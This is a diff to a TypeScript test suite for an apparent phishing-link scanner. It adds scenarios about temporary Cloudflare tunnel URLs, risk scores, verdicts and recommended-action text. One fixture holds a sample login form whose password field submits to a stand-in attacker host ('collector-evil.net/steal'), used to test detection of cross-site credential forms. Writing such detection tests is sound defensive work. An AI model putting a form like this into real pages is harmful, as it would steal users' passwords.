@@ -318,26 +318,62 @@ interface Scenario {
   expectClassification?: string;
   expectVideoId?: string;
   expectOriginalUrl?: string;
+  expectVerdict?: "Safe" | "Low Risk" | "Suspicious" | "Dangerous" | "Inconclusive";
   expectVerificationStatus?: VerificationStatus;
+  expectSignalCount?: number;
+  expectRecommendedAction?: string;
   maxRedirects?: number;
   expectCheckDetails?: string[];
 }
 
 const scenarios: Scenario[] = [
   {
-    name: "Unresolved temporary tunnel keeps independent hostname evidence",
+    name: "Unresolved temporary tunnel keeps the tunnel signal only",
     url: "https://paper-acute-watt-davidson.trycloudflare.com/",
     dns: "nxdomain",
     env: {},
-    expected: "Inconclusive — NXDOMAIN with tunnel and generated-subdomain indicators",
-    expectScore: 38,
+    expected: "Inconclusive — NXDOMAIN with tunnel signal only",
+    expectScore: 18,
+    expectVerdict: "Inconclusive",
     expectSignal: "Temporary Cloudflare Tunnel",
-    expectVerificationStatus: "Suspicious",
+    expectNoSignal: "Hostname structure",
+    expectSignalCount: 1,
+    expectRecommendedAction:
+      "This link is inactive. Temporary tunnel links are often used in short-lived phishing campaigns. If you received it unexpectedly, do not try to open it later and report the sender.",
+    expectVerificationStatus: "Verification incomplete",
     expectCheckDetails: [
-      "Hostname structure is unusual",
       "DNS returned NXDOMAIN",
       "may be expired or temporarily unresolved",
     ],
+  },
+  {
+    name: "Resolved tunnel with a cross-site password form scores higher",
+    url: "https://paper-acute-watt-davidson.trycloudflare.com/login",
+    dns: "ok",
+    env: { GOOGLE_SAFE_BROWSING_API_KEY: "testkey" },
+    expected: "Suspicious — tunnel plus cross-site credential form",
+    expectScore: 78,
+    expectVerdict: "Suspicious",
+    expectSignal: "Password form submits to a different site",
+    expectNoSignal: "Hostname structure",
+    page: {
+      html: `<form action="https://collector-evil.net/steal" method="post">
+        <input type="password" name="password">
+      </form>`,
+    },
+    expectCheckDetail: "Password form submits to a different site.",
+  },
+  {
+    name: "Normal multiword subdomain on an unknown domain still scores as before",
+    url: "https://paper-acute-watt-davidson.example.com/",
+    dns: "ok",
+    env: {},
+    expected: "Inconclusive — generated subdomain structure is still scored on unknown domains",
+    expectScore: 20,
+    expectVerdict: "Inconclusive",
+    expectSignal: "multiword generated-looking subdomain slug",
+    expectNoSignal: "Temporary Cloudflare Tunnel",
+    expectSignalCount: 1,
   },
   {
     name: "Legitimate Cloudflare tunnel is a caution indicator, not malicious",
@@ -839,6 +875,19 @@ async function main() {
 
     const problems: string[] = [];
     if (!match) problems.push(`verdict ${result.verdict} not in "${s.expected}"`);
+    if (s.expectVerdict && result.verdict !== s.expectVerdict) {
+      problems.push(`verdict ${result.verdict}, expected ${s.expectVerdict}`);
+    }
+    if (s.expectSignalCount !== undefined && signalsOf(result).length !== s.expectSignalCount) {
+      problems.push(
+        `signal count ${signalsOf(result).length}, expected ${s.expectSignalCount}`,
+      );
+    }
+    if (s.expectRecommendedAction && result.recommendedAction !== s.expectRecommendedAction) {
+      problems.push(
+        `recommendation ${result.recommendedAction}, expected ${s.expectRecommendedAction}`,
+      );
+    }
     if (s.expectHostname && result.hostname !== s.expectHostname) {
       problems.push(`hostname ${result.hostname}, expected ${s.expectHostname}`);
     }
